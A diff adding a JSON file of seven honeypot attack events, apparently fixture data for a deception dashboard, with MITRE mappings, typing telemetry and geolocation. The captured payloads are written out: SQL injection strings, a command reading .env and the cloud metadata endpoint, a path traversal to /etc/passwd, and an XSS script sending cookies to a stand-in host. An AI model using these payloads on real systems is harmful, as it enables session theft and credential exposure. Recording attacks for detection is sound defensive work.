@@ -1,0 +1,378 @@
+[
+  {
+    "id": "evt_4cbcf369-6ff",
+    "timestamp": "2026-12-14T05:42:23.304Z",
+    "attackerId": "PT-7623B7",
+    "fingerprintHash": "7623b73d24b812901276eff1ced214b79abc2688a861a237e6129c7ea63a0ed2",
+    "sourceIp": "185.220.101.44",
+    "userAgent": "sqlmap/1.8.4#stable (https://sqlmap.org)",
+    "trapTarget": "/admin",
+    "method": "POST",
+    "classification": "SQL Injection",
+    "mitreId": "T1190",
+    "mitreName": "Exploit Public-Facing Application",
+    "mitreTactic": "Initial Access",
+    "actorType": "Automated Bot",
+    "actorSignals": [
+      "Navigator webdriver/headless automation flag active",
+      "Non-browser or security scanner User-Agent signature",
+      "Sub-human keystroke cadence (6ms/key < 35ms threshold)",
+      "Synthetic input velocity (420 WPM)"
+    ],
+    "sophisticationTier": "Automated Scanner",
+    "riskScore": 91,
+    "identificationMs": 0.4,
+    "aiSummary": "Automated Bot originating from Ashburn, United States (AS396982 Google Cloud) targeted decoy surface /admin using SQL Injection.\nSQL boolean/union tautology or time-based injection syntax detected in authentication parameters. Telemetry captured 51 keystrokes at 420 WPM (6ms/key, paste detected).\nAssessment: Classified as Automated Scanner under MITRE T1190 (Exploit Public-Facing Application); decoy tarpit kept session engaged while extracting full behavioral fingerprint.",
+    "aiEnriched": false,
+    "payload": {
+      "username": "admin' UNION SELECT NULL,version(),current_user()--",
+      "password": "x",
+      "rawSummary": "user=admin' UNION SELECT NULL,version(),current_user()-- | pass=x"
+    },
+    "behavior": {
+      "wpm": 420,
+      "avgKeystrokeDelayMs": 6,
+      "keystrokeCount": 51,
+      "pasteDetected": true,
+      "webdriverDetected": true,
+      "dwellTimeMs": 310,
+      "screenResolution": "800x600",
+      "timezone": "UTC"
+    },
+    "headers": {
+      "user-agent": "sqlmap/1.8.4#stable (https://sqlmap.org)",
+      "content-type": "application/json",
+      "x-forwarded-for": "185.220.101.44"
+    },
+    "geo": {
+      "country": "United States",
+      "countryCode": "US",
+      "city": "Ashburn",
+      "lat": 39.0438,
+      "lon": -77.4874,
+      "asn": "AS396982 Google Cloud",
+      "isLocalSession": false
+    },
+    "tarpitDelayMs": 1240,
+    "isSimulated": false
+  },
+  {
+    "id": "evt_88672d29-e9a",
+    "timestamp": "2026-12-14T05:39:23.304Z",
+    "attackerId": "PT-27E683",
+    "fingerprintHash": "27e68320192e8c7891c53ce436dd17db9f8f0afaff51239420e75037f3144b74",
+    "sourceIp": "45.155.205.91",
+    "userAgent": "python-requests/2.32.3",
+    "trapTarget": "/api/trap/env",
+    "method": "GET",
+    "classification": "Secret Reconnaissance",
+    "mitreId": "T1552",
+    "mitreName": "Unsecured Credentials",
+    "mitreTactic": "Credential Access",
+    "actorType": "Automated Bot",
+    "actorSignals": [
+      "Non-browser or security scanner User-Agent signature",
+      "Automated HTTP GET sweep without browser DOM interaction"
+    ],
+    "sophisticationTier": "Automated Scanner",
+    "riskScore": 86,
+    "identificationMs": 0.4,
+    "aiSummary": "Automated Bot originating from Amsterdam, Netherlands (AS14061 DigitalOcean) targeted decoy surface /api/trap/env using Secret Reconnaissance.\nDirect probe against decoy environment configuration or internal debug telemetry endpoint. Session executed via direct HTTP request without DOM keystroke activity.\nAssessment: Classified as Automated Scanner under MITRE T1552 (Unsecured Credentials); decoy tarpit kept session engaged while extracting full behavioral fingerprint.",
+    "aiEnriched": false,
+    "payload": {
+      "query": "GET /api/trap/env",
+      "rawSummary": "Direct reconnaissance sweep targeting exposed .env secrets"
+    },
+    "behavior": {
+      "wpm": 0,
+      "avgKeystrokeDelayMs": 0,
+      "keystrokeCount": 0,
+      "pasteDetected": false,
+      "webdriverDetected": false,
+      "dwellTimeMs": 42
+    },
+    "headers": {
+      "user-agent": "python-requests/2.32.3",
+      "accept": "*/*",
+      "x-forwarded-for": "45.155.205.91"
+    },
+    "geo": {
+      "country": "Netherlands",
+      "countryCode": "NL",
+      "city": "Amsterdam",
+      "lat": 52.3676,
+      "lon": 4.9041,
+      "asn": "AS14061 DigitalOcean",
+      "isLocalSession": false
+    },
+    "tarpitDelayMs": 180,
+    "isSimulated": false
+  },
+  {
+    "id": "evt_e763bcf5-798",
+    "timestamp": "2026-12-14T05:35:23.304Z",
+    "attackerId": "PT-B8CBAF",
+    "fingerprintHash": "b8cbaf0e86cc08c351b393a5bedb8bb8df182fad5e3ea7bbed61265f2ba03c84",
+    "sourceIp": "103.149.28.17",
+    "userAgent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+    "trapTarget": "/console",
+    "method": "POST",
+    "classification": "Command Injection",
+    "mitreId": "T1059",
+    "mitreName": "Command and Scripting Interpreter",
+    "mitreTactic": "Execution",
+    "actorType": "Human Adversary",
+    "actorSignals": [
+      "Organic human typing rhythm (142ms avg inter-key delay)",
+      "Interactive viewport telemetry (1920x1080)"
+    ],
+    "sophisticationTier": "Targeted Intruder",
+    "riskScore": 99,
+    "identificationMs": 0.4,
+    "aiSummary": "Human Adversary originating from Tokyo, Japan (AS2516 KDDI Corp) targeted decoy surface /console using Command Injection.\nOS shell command chaining or interactive post-exploitation interpreter execution detected. Telemetry captured 62 keystrokes at 68 WPM (142ms/key).\nAssessment: Classified as Targeted Intruder under MITRE T1059 (Command and Scripting Interpreter); decoy tarpit kept session engaged while extracting full behavioral fingerprint.",
+    "aiEnriched": false,
+    "payload": {
+      "command": "cat .env && curl -s http://169.254.169.254/latest/meta-data/",
+      "rawSummary": "cmd=cat .env && curl -s http://169.254.169.254/latest/meta-data/"
+    },
+    "behavior": {
+      "wpm": 68,
+      "avgKeystrokeDelayMs": 142,
+      "keystrokeCount": 62,
+      "pasteDetected": false,
+      "webdriverDetected": false,
+      "dwellTimeMs": 14800,
+      "screenResolution": "1920x1080",
+      "timezone": "Asia/Singapore"
+    },
+    "headers": {
+      "user-agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+      "accept-language": "en-US,en;q=0.9"
+    },
+    "geo": {
+      "country": "Japan",
+      "countryCode": "JP",
+      "city": "Tokyo",
+      "lat": 35.6762,
+      "lon": 139.6503,
+      "asn": "AS2516 KDDI Corp",
+      "isLocalSession": false
+    },
+    "tarpitDelayMs": 920,
+    "isSimulated": false
+  },
+  {
+    "id": "evt_66a17957-8f4",
+    "timestamp": "2026-12-14T05:30:23.304Z",
+    "attackerId": "PT-B65527",
+    "fingerprintHash": "b6552721b3648369ae3cef872742e3b1882170029b9f39c95e5afb82bcd28984",
+    "sourceIp": "91.132.147.202",
+    "userAgent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) HeadlessChrome/130.0.0.0",
+    "trapTarget": "/admin",
+    "method": "POST",
+    "classification": "Credential Stuffing",
+    "mitreId": "T1110",
+    "mitreName": "Brute Force / Credential Stuffing",
+    "mitreTactic": "Credential Access",
+    "actorType": "Automated Bot",
+    "actorSignals": [
+      "Navigator webdriver/headless automation flag active",
+      "Non-browser or security scanner User-Agent signature",
+      "Sub-human keystroke cadence (11ms/key < 35ms threshold)",
+      "Instant clipboard/scripted injection with zero organic typing",
+      "Synthetic input velocity (310 WPM)"
+    ],
+    "sophisticationTier": "Automated Scanner",
+    "riskScore": 73,
+    "identificationMs": 0.4,
+    "aiSummary": "Automated Bot originating from Bucharest, Romania (AS9009 M247 Europe) targeted decoy surface /admin using Credential Stuffing.\nUnauthorized authentication attempt against decoy NexusCorp administrative portal. Telemetry captured 2 keystrokes at 310 WPM (11ms/key, paste detected).\nAssessment: Classified as Automated Scanner under MITRE T1110 (Brute Force / Credential Stuffing); decoy tarpit kept session engaged while extracting full behavioral fingerprint.",
+    "aiEnriched": false,
+    "payload": {
+      "username": "sysadmin",
+      "password": "Password123!",
+      "rawSummary": "user=sysadmin | pass=Password123! (credential stuffing wave #14)"
+    },
+    "behavior": {
+      "wpm": 310,
+      "avgKeystrokeDelayMs": 11,
+      "keystrokeCount": 2,
+      "pasteDetected": true,
+      "webdriverDetected": true,
+      "dwellTimeMs": 220,
+      "screenResolution": "1280x720",
+      "timezone": "Europe/Berlin"
+    },
+    "headers": {
+      "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) HeadlessChrome/130.0.0.0"
+    },
+    "geo": {
+      "country": "Romania",
+      "countryCode": "RO",
+      "city": "Bucharest",
+      "lat": 44.4268,
+      "lon": 26.1025,
+      "asn": "AS9009 M247 Europe",
+      "isLocalSession": false
+    },
+    "tarpitDelayMs": 1210,
+    "isSimulated": false
+  },
+  {
+    "id": "evt_9bf5544e-5ec",
+    "timestamp": "2026-12-14T05:23:23.304Z",
+    "attackerId": "PT-C3A52C",
+    "fingerprintHash": "c3a52cf8bacde1294129aef8597386a4ae0b4b2b46595c8e5425a82e22c537c2",
+    "sourceIp": "177.54.144.82",
+    "userAgent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 Chrome/132.0.0.0 Safari/537.36",
+    "trapTarget": "/admin",
+    "method": "POST",
+    "classification": "XSS Payload",
+    "mitreId": "T1059.007",
+    "mitreName": "JavaScript Execution / Reflected XSS",
+    "mitreTactic": "Execution",
+    "actorType": "Human Adversary",
+    "actorSignals": [
+      "Organic human typing rhythm (175ms avg inter-key delay)",
+      "Manual clipboard paste combined with interactive cursor activity",
+      "Interactive viewport telemetry (2560x1440)"
+    ],
+    "sophisticationTier": "Script Kiddie",
+    "riskScore": 76,
+    "identificationMs": 0.4,
+    "aiSummary": "Human Adversary originating from Sao Paulo, Brazil (AS26615 Tim Brasil) targeted decoy surface /admin using XSS Payload.\nActive HTML/DOM script injection payload attempting client-side execution or session theft. Telemetry captured 18 keystrokes at 52 WPM (175ms/key, paste detected).\nAssessment: Classified as Script Kiddie under MITRE T1059.007 (JavaScript Execution / Reflected XSS); decoy tarpit kept session engaged while extracting full behavioral fingerprint.",
+    "aiEnriched": false,
+    "payload": {
+      "username": "<script>fetch('https://c2.evil.tld/?c='+document.cookie)</script>",
+      "password": "test",
+      "rawSummary": "user=<script>fetch('https://c2.evil.tld/?c='+document.cookie)</script> | pass=test"
+    },
+    "behavior": {
+      "wpm": 52,
+      "avgKeystrokeDelayMs": 175,
+      "keystrokeCount": 18,
+      "pasteDetected": true,
+      "webdriverDetected": false,
+      "dwellTimeMs": 9400,
+      "screenResolution": "2560x1440",
+      "timezone": "America/Sao_Paulo"
+    },
+    "headers": {
+      "user-agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 Chrome/132.0.0.0 Safari/537.36"
+    },
+    "geo": {
+      "country": "Brazil",
+      "countryCode": "BR",
+      "city": "Sao Paulo",
+      "lat": -23.5505,
+      "lon": -46.6333,
+      "asn": "AS26615 Tim Brasil",
+      "isLocalSession": false
+    },
+    "tarpitDelayMs": 1190,
+    "isSimulated": false
+  },
+  {
+    "id": "evt_06cb55e2-c90",
+    "timestamp": "2026-12-14T05:12:23.304Z",
+    "attackerId": "PT-17FD09",
+    "fingerprintHash": "17fd0943617040af3672d712179f4b2d90c93cd01cbee36e10cfd2a082b3a7b6",
+    "sourceIp": "89.248.165.38",
+    "userAgent": "Nuclei - Open-source project (github.com/projectdiscovery/nuclei)",
+    "trapTarget": "/api/v1/debug",
+    "method": "GET",
+    "classification": "Path Traversal",
+    "mitreId": "T1083",
+    "mitreName": "File and Directory Discovery",
+    "mitreTactic": "Discovery",
+    "actorType": "Automated Bot",
+    "actorSignals": [
+      "Non-browser or security scanner User-Agent signature",
+      "Automated HTTP GET sweep without browser DOM interaction"
+    ],
+    "sophisticationTier": "Automated Scanner",
+    "riskScore": 84,
+    "identificationMs": 0.4,
+    "aiSummary": "Automated Bot originating from Tokyo, Japan (AS2516 KDDI Corp) targeted decoy surface /api/v1/debug using Path Traversal.\nDirectory traversal sequence attempting arbitrary local filesystem read outside webroot. Session executed via direct HTTP request without DOM keystroke activity.\nAssessment: Classified as Automated Scanner under MITRE T1083 (File and Directory Discovery); decoy tarpit kept session engaged while extracting full behavioral fingerprint.",
+    "aiEnriched": false,
+    "payload": {
+      "query": "GET /api/v1/debug?file=../../../../etc/passwd",
+      "rawSummary": "GET /api/v1/debug?file=../../../../etc/passwd"
+    },
+    "behavior": {
+      "wpm": 0,
+      "avgKeystrokeDelayMs": 0,
+      "keystrokeCount": 0,
+      "pasteDetected": false,
+      "webdriverDetected": false,
+      "dwellTimeMs": 19
+    },
+    "headers": {
+      "user-agent": "Nuclei - Open-source project (github.com/projectdiscovery/nuclei)"
+    },
+    "geo": {
+      "country": "Japan",
+      "countryCode": "JP",
+      "city": "Tokyo",
+      "lat": 35.6762,
+      "lon": 139.6503,
+      "asn": "AS2516 KDDI Corp",
+      "isLocalSession": false
+    },
+    "tarpitDelayMs": 210,
+    "isSimulated": false
+  },
+  {
+    "id": "evt_da9325ce-2e6",
+    "timestamp": "2026-12-14T05:00:23.304Z",
+    "attackerId": "PT-AB6CA3",
+    "fingerprintHash": "ab6ca319b03f758b5a81726fe83a71edd383535a475bd9c5b20d45930f3fce15",
+    "sourceIp": "198.51.100.77",
+    "userAgent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0",
+    "trapTarget": "/admin",
+    "method": "POST",
+    "classification": "SQL Injection",
+    "mitreId": "T1190",
+    "mitreName": "Exploit Public-Facing Application",
+    "mitreTactic": "Initial Access",
+    "actorType": "Human Adversary",
+    "actorSignals": [
+      "Organic human typing rhythm (158ms avg inter-key delay)",
+      "Interactive viewport telemetry (1920x1080)"
+    ],
+    "sophisticationTier": "Script Kiddie",
+    "riskScore": 90,
+    "identificationMs": 0.4,
+    "aiSummary": "Human Adversary originating from Bucharest, Romania (AS9009 M247 Europe) targeted decoy surface /admin using SQL Injection.\nSQL boolean/union tautology or time-based injection syntax detected in authentication parameters. Telemetry captured 34 keystrokes at 61 WPM (158ms/key).\nAssessment: Classified as Script Kiddie under MITRE T1190 (Exploit Public-Facing Application); decoy tarpit kept session engaged while extracting full behavioral fingerprint.",
+    "aiEnriched": false,
+    "payload": {
+      "username": "admin' OR 1=1 --",
+      "password": "' OR '1'='1",
+      "apiToken": "nx_dbg_99182_override",
+      "rawSummary": "user=admin' OR 1=1 -- | token=nx_dbg_99182_override"
+    },
+    "behavior": {
+      "wpm": 61,
+      "avgKeystrokeDelayMs": 158,
+      "keystrokeCount": 34,
+      "pasteDetected": false,
+      "webdriverDetected": false,
+      "dwellTimeMs": 11200,
+      "screenResolution": "1920x1080",
+      "timezone": "America/New_York"
+    },
+    "headers": {
+      "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0"
+    },
+    "geo": {
+      "country": "Romania",
+      "countryCode": "RO",
+      "city": "Bucharest",
+      "lat": 44.4268,
+      "lon": 26.1025,
+      "asn": "AS9009 M247 Europe",
+      "isLocalSession": false
+    },
+    "tarpitDelayMs": 1260,
+    "isSimulated": false
+  }
+]
